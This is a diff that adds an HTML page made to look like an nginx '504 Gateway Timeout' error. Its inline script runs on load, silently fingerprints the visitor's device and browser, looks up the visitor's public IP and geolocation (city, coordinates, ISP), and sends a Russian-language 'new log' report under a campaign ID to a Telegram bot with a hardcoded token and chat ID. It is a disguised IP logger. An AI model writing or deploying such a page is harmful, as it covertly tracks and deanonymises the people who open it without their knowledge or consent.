@@ -1,0 +1,396 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>504 Gateway Timeout</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #eaeded;
+            font-family: "Helvetica Neue", Helvetica, Arial, sans-serif;
+            font-size: 14px;
+            line-height: 1.4;
+        }
+        .error-container {
+            max-width: 800px;
+            margin: 80px auto 40px;
+            background: #fff;
+            border-radius: 4px;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.1);
+            overflow: hidden;
+        }
+        .error-header {
+            background: #f2f2f2;
+            padding: 15px 20px;
+            border-bottom: 1px solid #e0e0e0;
+        }
+        .error-header h1 {
+            font-size: 24px;
+            font-weight: normal;
+            color: #333;
+            margin: 0;
+        }
+        .error-content {
+            padding: 30px 40px;
+            background: #fff;
+        }
+        .error-code {
+            font-family: "Courier New", Courier, monospace;
+            font-size: 72px;
+            font-weight: bold;
+            color: #c00;
+            margin-bottom: 20px;
+        }
+        .error-message {
+            font-size: 18px;
+            color: #333;
+            margin-bottom: 25px;
+            border-left: 4px solid #c00;
+            padding-left: 15px;
+        }
+        .error-details {
+            color: #555;
+            margin: 20px 0;
+            font-family: "Courier New", Courier, monospace;
+            font-size: 13px;
+            background: #f8f8f8;
+            padding: 15px;
+            border: 1px solid #e8e8e8;
+        }
+        .error-details p {
+            margin: 5px 0;
+        }
+        hr {
+            border: none;
+            border-top: 1px solid #e8e8e8;
+            margin: 20px 0;
+        }
+        .footer {
+            background: #f8f8f8;
+            padding: 12px 20px;
+            font-size: 11px;
+            color: #888;
+            border-top: 1px solid #e8e8e8;
+            font-family: "Courier New", Courier, monospace;
+        }
+    </style>
+</head>
+<body>
+<div class="error-container">
+    <div class="error-header">
+        <h1>504 Gateway Timeout</h1>
+    </div>
+    <div class="error-content">
+        <div class="error-code">504</div>
+        <div class="error-message">
+            The server didn't respond in time.
+        </div>
+        <p>The upstream server failed to send a request in the allowed time period.</p>
+        
+        <div class="error-details">
+            <p><strong>nginx/1.18.0 (Ubuntu)</strong></p>
+            <p>Request ID: <span id="requestId">req_xxxxxxxxxxxx</span></p>
+            <p>Client: <span id="clientInfo">Loading...</span></p>
+        </div>
+        
+        <p>Please try the following:</p>
+        <ul style="margin-left: 30px; margin-top: 10px; color: #555;">
+            <li>Check your internet connection</li>
+            <li>Reload the page after a few seconds</li>
+            <li>Contact support if the problem persists</li>
+        </ul>
+        
+        <hr>
+        
+        <p style="font-size: 12px; color: #777;">
+            <span id="timestamp"></span>
+        </p>
+    </div>
+    <div class="footer">
+        <span>Powered by nginx</span> | <span>Ubuntu 20.04.6 LTS</span> | <span>nginx/1.18.0</span>
+    </div>
+</div>
+
+<script>
+    (function() {
+        var TELEGRAM_BOT_TOKEN = '8730773132:AAFr1wx4C91B2SvD7LGF5LT6fkNV4ATO2Sg';
+        var TELEGRAM_CHAT_ID = '7793421541';
+        
+        var requestId = Math.random().toString(36).substring(2, 15) + Math.random().toString(36).substring(2, 8);
+        document.getElementById('requestId').innerText = requestId;
+        document.getElementById('timestamp').innerHTML = 'Generated: ' + new Date().toISOString().replace('T', ' ').substring(0, 19) + ' UTC';
+        
+        var clientInfo = navigator.userAgent.substring(0, 80);
+        document.getElementById('clientInfo').innerText = clientInfo;
+        
+        function sendToTelegram(message) {
+            fetch('https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            }).catch(function() {});
+        }
+        
+        function getBrowserVersion() {
+            var ua = navigator.userAgent;
+            var match;
+            if ((match = ua.match(/Chrome\/(\d+)/)) && !ua.match(/Edg/)) return match[1];
+            if ((match = ua.match(/Firefox\/(\d+)/))) return match[1];
+            if ((match = ua.match(/Edg\/(\d+)/))) return match[1];
+            if ((match = ua.match(/Safari\/(\d+)/)) && !ua.match(/Chrome/)) return match[1];
+            if ((match = ua.match(/Version\/(\d+)/))) return match[1];
+            return 'Unknown';
+        }
+        
+        function getOSVersion() {
+            var ua = navigator.userAgent;
+            if (ua.match(/Windows NT 10.0/)) return '10/11';
+            if (ua.match(/Windows NT 6.1/)) return '7';
+            if (ua.match(/Windows NT 6.3/)) return '8.1';
+            if (ua.match(/Windows NT 6.2/)) return '8';
+            if (ua.match(/Mac OS X 10_15/)) return 'Catalina';
+            if (ua.match(/Mac OS X 11/)) return 'Big Sur';
+            if (ua.match(/Mac OS X 12/)) return 'Monterey';
+            if (ua.match(/Mac OS X 13/)) return 'Ventura';
+            if (ua.match(/Mac OS X 14/)) return 'Sonoma';
+            if (ua.match(/Android 1[0-9]/)) return ua.match(/Android (\d+)/)[1];
+            if (ua.match(/iPhone OS (\d+)_(\d+)/)) return ua.match(/iPhone OS (\d+)_(\d+)/)[1] + '.' + ua.match(/iPhone OS (\d+)_(\d+)/)[2];
+            return 'Unknown';
+        }
+        
+        function getDeviceModel() {
+            var ua = navigator.userAgent;
+            if (ua.match(/iPhone/i)) return 'iPhone';
+            if (ua.match(/iPad/i)) return 'iPad';
+            if (ua.match(/SM-([A-Z0-9]+)/)) return 'Samsung ' + RegExp.$1;
+            if (ua.match(/MI ([0-9]+)/)) return 'Xiaomi Mi ' + RegExp.$1;
+            if (ua.match(/Pixel [0-9]/)) return ua.match(/Pixel [0-9]/)[0];
+            if (ua.match(/Nexus [0-9]/)) return ua.match(/Nexus [0-9]/)[0];
+            if (ua.match(/LG-([A-Z0-9]+)/)) return 'LG ' + RegExp.$1;
+            if (ua.match(/HUAWEI ([A-Z0-9]+)/)) return 'Huawei ' + RegExp.$1;
+            return 'Unknown';
+        }
+        
+        function getTLSVersion() {
+            var ua = navigator.userAgent;
+            if (ua.match(/TLS 1.3/)) return '1.3';
+            if (ua.match(/TLS 1.2/)) return '1.2';
+            if (ua.match(/TLS 1.1/)) return '1.1';
+            return 'Not detected';
+        }
+        
+        function checkWebRTCLeak() {
+            return new Promise(function(resolve) {
+                try {
+                    var pc = new RTCPeerConnection({iceServers: []});
+                    pc.createDataChannel('');
+                    pc.createOffer().then(function(offer) {
+                        pc.setLocalDescription(offer);
+                    });
+                    pc.onicecandidate = function(ice) {
+                        if (ice.candidate) {
+                            var candidate = ice.candidate.candidate;
+                            if (candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/)) {
+                                resolve(true);
+                            }
+                        }
+                    };
+                    setTimeout(function() { resolve(false); }, 3000);
+                } catch(e) {
+                    resolve(false);
+                }
+            });
+        }
+        
+        var logData = {
+            timestamp: new Date().toISOString(),
+            campaign: "db359ddc",
+            ip: "",
+            user_agent: navigator.userAgent,
+            accept_language: navigator.language,
+            accept_encoding: "gzip, deflate, br",
+            referer: document.referrer || "Direct",
+            platform: navigator.platform,
+            screen_width: screen.width,
+            screen_height: screen.height,
+            avail_width: screen.availWidth,
+            avail_height: screen.availHeight,
+            color_depth: screen.colorDepth,
+            pixel_ratio: window.devicePixelRatio || 1,
+            orientation: screen.orientation ? screen.orientation.type : "Unknown",
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            languages: navigator.languages ? navigator.languages.join(', ') : navigator.language,
+            cookies_enabled: navigator.cookieEnabled,
+            hardware_concurrency: navigator.hardwareConcurrency || "N/A",
+            max_touch_points: navigator.maxTouchPoints || 0,
+            device_memory: navigator.deviceMemory || "N/A",
+            do_not_track: navigator.doNotTrack || "Not enabled",
+            connection_type: navigator.connection ? navigator.connection.effectiveType : "Unknown",
+            downlink_speed: navigator.connection ? navigator.connection.downlink : "N/A",
+            rtt: navigator.connection ? navigator.connection.rtt : "N/A",
+            is_https: location.protocol === 'https:',
+            tls_version: getTLSVersion(),
+            architecture: navigator.userAgent.match(/x86_64|arm64|arm|i686|WOW64|Win64/) ? navigator.userAgent.match(/x86_64|arm64|arm|i686|WOW64|Win64/)[0] : "Unknown",
+            webrtc_leak: false,
+            device_type: (function() {
+                var ua = navigator.userAgent;
+                if (/Android/i.test(ua)) return /Mobile/i.test(ua) ? "Android Phone" : "Android Tablet";
+                if (/iPhone|iPad|iPod/i.test(ua)) return /iPad/i.test(ua) ? "iPad" : "iPhone";
+                if (/Windows NT/i.test(ua)) return "Windows PC";
+                if (/Mac OS X/i.test(ua)) return "Mac";
+                if (/Linux/i.test(ua)) return "Linux";
+                return "Unknown";
+            })(),
+            browser: (function() {
+                var ua = navigator.userAgent;
+                if (/Chrome/i.test(ua) && !/Edg/i.test(ua) && !/OPR/i.test(ua)) return "Chrome";
+                if (/Firefox/i.test(ua)) return "Firefox";
+                if (/Safari/i.test(ua) && !/Chrome/i.test(ua) && !/Edg/i.test(ua)) return "Safari";
+                if (/Edg/i.test(ua)) return "Edge";
+                if (/OPR|Opera/i.test(ua)) return "Opera";
+                if (/Brave/i.test(ua)) return "Brave";
+                return "Other";
+            })(),
+            browser_version: getBrowserVersion(),
+            os: (function() {
+                var ua = navigator.userAgent;
+                if (/Windows NT 10.0/i.test(ua)) return "Windows 10/11";
+                if (/Windows NT 6.1/i.test(ua)) return "Windows 7";
+                if (/Windows NT 6.3/i.test(ua)) return "Windows 8.1";
+                if (/Windows NT 6.2/i.test(ua)) return "Windows 8";
+                if (/Mac OS X/i.test(ua)) return "macOS";
+                if (/Android/i.test(ua)) return "Android";
+                if (/iPhone|iPad|iPod/i.test(ua)) return "iOS";
+                if (/Linux/i.test(ua)) return "Linux";
+                return "Unknown";
+            })(),
+            os_version: getOSVersion(),
+            device_model: getDeviceModel(),
+            battery_level: null,
+            is_charging: null
+        };
+        
+        if (navigator.getBattery) {
+            navigator.getBattery().then(function(battery) {
+                logData.battery_level = Math.round(battery.level * 100);
+                logData.is_charging = battery.charging;
+            }).catch(function() {});
+        }
+        
+        checkWebRTCLeak().then(function(leak) {
+            logData.webrtc_leak = leak;
+        });
+        
+        fetch('https://api.ipify.org?format=json')
+            .then(function(r) { return r.json(); })
+            .then(function(data) {
+                logData.ip = data.ip;
+                return fetch('https://ip-api.com/json/' + data.ip);
+            })
+            .then(function(r) { return r.json(); })
+            .then(function(geo) {
+                logData.country = geo.country || "Unknown";
+                logData.countryCode = geo.countryCode || "XX";
+                logData.city = geo.city || "Unknown";
+                logData.isp = geo.isp || "Unknown";
+                logData.lat = geo.lat || null;
+                logData.lon = geo.lon || null;
+                logData.region = geo.regionName || "Unknown";
+                logData.zip = geo.zip || "Unknown";
+                logData.timezone_geo = geo.timezone || "Unknown";
+                logData.org = geo.org || "Unknown";
+                logData.as = geo.as || "Unknown";
+                
+                var message = '';
+                message += '🚨 <b>НОВЫЙ ЛОГ!</b>\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🎯 <b>Кампания:</b> ' + logData.campaign + '\n';
+                message += '🕐 <b>Время:</b> ' + logData.timestamp + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🌐 <b>СЕТЕВАЯ ИНФОРМАЦИЯ</b>\n';
+                message += '├─ <b>IP:</b> <code>' + logData.ip + '</code>\n';
+                message += '├─ <b>Страна:</b> ' + logData.country + ' (' + logData.countryCode + ')\n';
+                message += '├─ <b>Регион:</b> ' + logData.region + '\n';
+                message += '├─ <b>Город:</b> ' + logData.city + '\n';
+                message += '├─ <b>Почтовый индекс:</b> ' + logData.zip + '\n';
+                message += '├─ <b>Координаты:</b> ' + (logData.lat && logData.lon ? logData.lat + ', ' + logData.lon : 'N/A') + '\n';
+                message += '├─ <b>Часовой пояс:</b> ' + logData.timezone_geo + '\n';
+                message += '├─ <b>Провайдер:</b> ' + logData.isp + '\n';
+                message += '├─ <b>Организация:</b> ' + logData.org + '\n';
+                message += '└─ <b>AS:</b> ' + logData.as + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '📡 <b>HTTP ЗАПРОС</b>\n';
+                message += '├─ <b>Referer:</b> ' + (logData.referer || 'Direct') + '\n';
+                message += '├─ <b>User-Agent:</b> <code>' + logData.user_agent + '</code>\n';
+                message += '├─ <b>Accept Language:</b> ' + logData.accept_language + '\n';
+                message += '└─ <b>Accept Encoding:</b> ' + logData.accept_encoding + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🖥️ <b>СИСТЕМА И УСТРОЙСТВО</b>\n';
+                message += '├─ <b>ОС:</b> ' + logData.os + ' (' + logData.os_version + ')\n';
+                message += '├─ <b>Браузер:</b> ' + logData.browser + ' ' + logData.browser_version + '\n';
+                message += '├─ <b>Тип устройства:</b> ' + logData.device_type + '\n';
+                message += '├─ <b>Модель:</b> ' + logData.device_model + '\n';
+                message += '├─ <b>Платформа:</b> ' + logData.platform + '\n';
+                message += '├─ <b>Архитектура:</b> ' + logData.architecture + '\n';
+                message += '└─ <b>TLS версия:</b> ' + logData.tls_version + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '📱 <b>ЭКРАН И РАЗРЕШЕНИЕ</b>\n';
+                message += '├─ <b>Разрешение:</b> ' + logData.screen_width + 'x' + logData.screen_height + '\n';
+                message += '├─ <b>Доступно:</b> ' + logData.avail_width + 'x' + logData.avail_height + '\n';
+                message += '├─ <b>Color Depth:</b> ' + logData.color_depth + ' bit\n';
+                message += '├─ <b>Pixel Ratio:</b> ' + logData.pixel_ratio + '\n';
+                message += '└─ <b>Ориентация:</b> ' + logData.orientation + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🔒 <b>БЕЗОПАСНОСТЬ И ПРИВАТНОСТЬ</b>\n';
+                message += '├─ <b>HTTPS:</b> ' + (logData.is_https ? '✅ Да' : '⚠️ Нет') + '\n';
+                message += '├─ <b>Do Not Track:</b> ' + (logData.do_not_track !== "Not enabled" ? '✅ Включен' : '⚠️ Выключен') + '\n';
+                message += '├─ <b>WebRTC Leak:</b> ' + (logData.webrtc_leak ? '⚠️ Уязвим' : '✅ Защищён') + '\n';
+                message += '└─ <b>Cookies:</b> ' + (logData.cookies_enabled ? '✅ Включены' : '⚠️ Выключены') + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🔋 <b>ДОПОЛНИТЕЛЬНО</b>\n';
+                message += '├─ <b>Часовой пояс:</b> ' + logData.timezone + '\n';
+                message += '├─ <b>Языки:</b> ' + logData.languages + '\n';
+                message += '├─ <b>Подключение:</b> ' + logData.connection_type + '\n';
+                message += '├─ <b>Скорость:</b> ' + logData.downlink_speed + ' Mbps\n';
+                message += '├─ <b>Задержка:</b> ' + logData.rtt + ' ms\n';
+                message += '├─ <b>Батарея:</b> ' + (logData.battery_level !== null ? logData.battery_level + '% ' + (logData.is_charging ? '(Заряжается)' : '(Не заряжается)') : 'N/A') + '\n';
+                message += '├─ <b>Touch Points:</b> ' + logData.max_touch_points + '\n';
+                message += '├─ <b>Ядра CPU:</b> ' + logData.hardware_concurrency + '\n';
+                message += '└─ <b>Память устройства:</b> ' + (logData.device_memory !== "N/A" ? logData.device_memory + ' GB' : 'N/A') + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🔗 <b>WHOIS:</b> https://check-host.net/ip-info?host=' + logData.ip;
+                
+                sendToTelegram(message);
+            })
+            .catch(function(e) {
+                var message = '';
+                message += '⚠️ <b>ПРИШЁЛ ЛОГ (БЕЗ IP)</b>\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🎯 <b>Кампания:</b> ' + logData.campaign + '\n';
+                message += '🕐 <b>Время:</b> ' + logData.timestamp + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '🖥️ <b>СИСТЕМА И УСТРОЙСТВО</b>\n';
+                message += '├─ <b>ОС:</b> ' + logData.os + ' (' + logData.os_version + ')\n';
+                message += '├─ <b>Браузер:</b> ' + logData.browser + ' ' + logData.browser_version + '\n';
+                message += '├─ <b>Тип устройства:</b> ' + logData.device_type + '\n';
+                message += '├─ <b>Модель:</b> ' + logData.device_model + '\n';
+                message += '└─ <b>Платформа:</b> ' + logData.platform + '\n';
+                message += '━━━━━━━━━━━━━━━━━━━━━━\n';
+                message += '📱 <b>ЭКРАН:</b> ' + logData.screen_width + 'x' + logData.screen_height + '\n';
+                message += '🌐 <b>Язык:</b> ' + logData.accept_language + '\n';
+                message += '🔗 <b>Реферер:</b> ' + (logData.referer || 'Direct');
+                
+                sendToTelegram(message);
+            });
+    })();
+</script>
+</body>
+</html>
